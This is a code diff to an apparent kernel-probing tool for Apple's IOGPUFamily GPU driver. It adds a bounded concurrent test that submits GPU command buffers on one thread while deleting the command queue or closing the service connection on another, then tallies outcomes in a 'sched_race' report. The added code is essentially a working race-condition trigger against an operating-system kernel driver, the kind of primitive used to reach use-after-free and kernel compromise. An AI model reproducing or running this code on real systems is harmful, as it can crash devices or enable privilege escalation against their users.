@@ -8,6 +8,7 @@
 #import <mach/mach.h>
 #import <mach-o/getsect.h>
 #import <mach-o/loader.h>
+#import <stdatomic.h>
 
 static BOOL KPSafeReadU8(vm_address_t addr, vm_size_t offset, uint8_t *outVal) {
     if (!addr || !outVal) return NO;
@@ -2385,6 +2386,117 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                 }
                 if (isoRes.count > 0) {
                     [report appendFormat:@"  IOGPU spill_iso: [%@]\n", [isoRes componentsJoinedByString:@", "]];
+                }
+
+                // Bounded 12x concurrent IOGPUCommandQueue submit (sel=25 kc_sleep2) vs sel=7 / IOServiceClose (IOGPUFamily old#1040)
+                {
+                    int srOk = 0, srInv = 0, srErr = 0;
+                    kern_return_t srFirstErr = KERN_SUCCESS;
+                    dispatch_queue_t sQ = dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0);
+                    dispatch_group_t sGrp = dispatch_group_create();
+                    for (int sri = 0; sri < 12; sri++) {
+                        kp_io_connect_t sConn = 0;
+                        if (io->serviceOpen(gpuSvc, mach_task_self(), 1, &sConn) != KERN_SUCCESS || !sConn) continue;
+                        uint8_t *sCqIn = (uint8_t *)calloc(1, cqHitSz);
+                        uint8_t sCqOut[16] = {0};
+                        size_t sCqOutSz = sizeof(sCqOut);
+                        uint32_t sCqId = 0;
+                        if (sCqIn && io->callMethod(sConn, 6, NULL, 0, sCqIn, cqHitSz, NULL, NULL, sCqOut, &sCqOutSz) == KERN_SUCCESS) {
+                            memcpy(&sCqId, sCqOut, 4);
+                        }
+                        if (sCqIn) free(sCqIn);
+                        uint64_t sNqArgs[2] = { 0x1000ULL, 1ULL };
+                        uint64_t sNqOut[2] = {0};
+                        size_t sNqOutSz = sizeof(sNqOut);
+                        kern_return_t sNqKr = io->callMethod(sConn, 14, sNqArgs, 2, NULL, 0, NULL, NULL, sNqOut, &sNqOutSz);
+                        uint32_t sNqId = (sNqKr == KERN_SUCCESS) ? (uint32_t)(sNqOut[1] & 0xffffffffULL) : 0;
+                        if (sCqId != 0 && sNqId != 0) {
+                            uint64_t sSnq[2] = { (uint64_t)sCqId, (uint64_t)sNqId };
+                            io->callMethod(sConn, 24, sSnq, 2, NULL, 0, NULL, NULL, NULL, NULL);
+                        }
+                        uint64_t sSArgs[2] = { 0x4000, 0 };
+                        uint64_t sCmdShm[2] = {0}, sSegShm[2] = {0};
+                        size_t sCmdSz = sizeof(sCmdShm), sSegSz = sizeof(sSegShm);
+                        kern_return_t sC1 = io->callMethod(sConn, 12, sSArgs, 2, NULL, 0, NULL, NULL, sCmdShm, &sCmdSz);
+                        kern_return_t sC2 = io->callMethod(sConn, 12, sSArgs, 2, NULL, 0, NULL, NULL, sSegShm, &sSegSz);
+                        if (sCqId != 0 && sC1 == KERN_SUCCESS && sC2 == KERN_SUCCESS && sCmdShm[0] && sSegShm[0]) {
+                            uint8_t *sBase = (uint8_t *)(uintptr_t)sCmdShm[0];
+                            memset(sBase, 0, 0x1000);
+                            uint32_t kId = 2U, kSz = 0x10U;
+                            uint64_t kMs = 2ULL;
+                            memcpy(sBase + 0, &kId, 4);
+                            memcpy(sBase + 4, &kSz, 4);
+                            memcpy(sBase + 8, &kMs, 8);
+                            uint32_t *sSeg = (uint32_t *)(uintptr_t)sSegShm[0];
+                            memset(sSeg, 0, 0x200);
+                            sSeg[0] = 1;
+                            sSeg[2] = 1U;
+                            sSeg[3] = 0xC0000001U;
+                            sSeg[4] = 0U;
+                            sSeg[5] = kSz;
+                            uint8_t *sCbIn = (uint8_t *)calloc(1, subHitSz);
+                            if (sCbIn) {
+                                uint32_t sCmdId = (uint32_t)(sCmdShm[1] >> 32);
+                                uint32_t sSegId = (uint32_t)(sSegShm[1] >> 32);
+                                memcpy(sCbIn + 0, &sCmdId, 4);
+                                memcpy(sCbIn + 4, &sSegId, 4);
+                                memcpy(sCbIn + 16, &kSz, 4);
+                                kern_return_t sRetKr = mach_port_mod_refs(mach_task_self(), sConn, MACH_PORT_RIGHT_SEND, 1);
+                                __block atomic_int sGate = 0;
+                                __block kern_return_t thSubKr = KERN_FAILURE;
+                                dispatch_group_async(sGrp, sQ, ^{
+                                    uint64_t sSc25[4] = { (uint64_t)sCqId, 0, 1, (uint64_t)subHitSz };
+                                    uint32_t sOc25 = 1;
+                                    uint64_t sOut25 = 0;
+                                    atomic_store_explicit(&sGate, 1, memory_order_release);
+                                    while (atomic_load_explicit(&sGate, memory_order_acquire) < 2) {
+                                    }
+                                    if ((sri & 3) == 1) usleep(1);
+                                    thSubKr = io->callMethod(sConn, 25, sSc25, 4, sCbIn, subHitSz, &sOut25, &sOc25, NULL, NULL);
+                                });
+                                while (atomic_load_explicit(&sGate, memory_order_acquire) < 1) {
+                                }
+                                atomic_store_explicit(&sGate, 2, memory_order_release);
+                                if ((sri & 3) == 2) usleep(1);
+                                if (sri & 1) {
+                                    uint64_t delSCq = (uint64_t)sCqId;
+                                    io->callMethod(sConn, 7, &delSCq, 1, NULL, 0, NULL, NULL, NULL, NULL);
+                                    io->serviceClose(sConn);
+                                } else {
+                                    io->serviceClose(sConn);
+                                }
+                                dispatch_group_wait(sGrp, DISPATCH_TIME_FOREVER);
+                                if (sRetKr == KERN_SUCCESS) {
+                                    mach_port_deallocate(mach_task_self(), sConn);
+                                }
+                                if (thSubKr == KERN_SUCCESS) {
+                                    srOk++;
+                                } else if (thSubKr == (kern_return_t)0x10000003 || thSubKr == (kern_return_t)0x10000004 || thSubKr == (kern_return_t)0xe00002c0) {
+                                    srInv++;
+                                } else {
+                                    if (srErr == 0) srFirstErr = thSubKr;
+                                    srErr++;
+                                }
+                                free(sCbIn);
+                            } else {
+                                io->serviceClose(sConn);
+                            }
+                        } else {
+                            io->serviceClose(sConn);
+                        }
+                        uint32_t so1 = 0, so2 = 0;
+                        KPQueryRegionTopObjID((vm_address_t)sCmdShm[0], &so1, NULL);
+                        KPQueryRegionTopObjID((vm_address_t)sSegShm[0], &so2, NULL);
+                        KPDeallocateIfSameObj((vm_address_t)sCmdShm[0], 0x4000, so1);
+                        KPDeallocateIfSameObj((vm_address_t)sSegShm[0], 0x4000, so2);
+                        if (sNqKr == KERN_SUCCESS && sNqOut[0]) {
+                            uint32_t snqo = 0;
+                            KPQueryRegionTopObjID((vm_address_t)sNqOut[0], &snqo, NULL);
+                            KPDeallocateIfSameObj((vm_address_t)sNqOut[0], 0x8000, snqo);
+                        }
+                    }
+                    [report appendFormat:@"  IOGPU sched_race: [ok=%d,inv=%d,err=%d:0x%x]\n",
+                     srOk, srInv, srErr, srFirstErr];
                 }
             }
         }
